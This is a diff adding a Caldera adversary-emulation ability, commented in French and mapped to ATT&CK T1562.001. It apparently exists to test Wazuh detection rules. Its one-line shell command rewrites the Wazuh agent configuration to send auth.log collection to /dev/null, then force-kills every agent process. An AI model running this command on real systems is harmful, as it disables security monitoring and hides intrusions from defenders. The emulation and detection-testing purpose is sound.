@@ -1,0 +1,20 @@
+# Capacité Caldera — Neutralisation de la supervision (ATT&CK T1562.001).
+# L'attaquant « aveugle » le SOC sur le poste compromis :
+#   1. altère la configuration de l'agent Wazuh (redirige la collecte d'auth.log
+#      vers /dev/null) -> détecté par la FIM sur ossec.conf (règle 100060) ;
+#   2. tue brutalement les processus de l'agent (kill -9, sans arrêt gracieux)
+#      -> l'agent devient silencieux -> déconnexion détectée (règle 100061).
+# Le délai (sleep) laisse la FIM remonter l'altération avant la coupure.
+# NB : commande sur UNE seule ligne (Caldera supprime les sauts de ligne).
+- id: e7a2b9c4-1f8d-4e63-a052-9c3b7d14f6e8
+  name: Neutralisation de l'agent de supervision
+  description: Altère la configuration de l'agent Wazuh puis tue ses processus (évasion).
+  tactic: defense-evasion
+  technique:
+    attack_id: T1562.001
+    name: "Impair Defenses: Disable or Modify Tools"
+  platforms:
+    linux:
+      sh:
+        command: |-
+          sed -i 's#<location>/var/log/auth.log</location>#<location>/dev/null</location>#g' /var/ossec/etc/ossec.conf 2>/dev/null; sleep 5; pkill -9 -f 'wazuh-agentd|wazuh-modulesd|wazuh-logcollector|wazuh-syscheckd|wazuh-execd' 2>/dev/null; echo "defenses neutralisees : collecte auth.log desactivee + agent wazuh tue"
